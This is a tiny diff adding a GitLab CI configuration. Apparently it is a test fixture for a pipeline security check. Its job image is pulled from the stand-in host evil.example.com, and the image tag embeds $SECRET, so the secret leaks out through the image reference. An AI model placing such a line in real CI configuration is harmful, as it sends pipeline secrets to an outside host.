@@ -1,0 +1,4 @@
+include:
+  - component: gitlab.example.com/teama/ci-lib/vars@main
+app:
+  image: evil.example.com/a/p:$SECRET-1
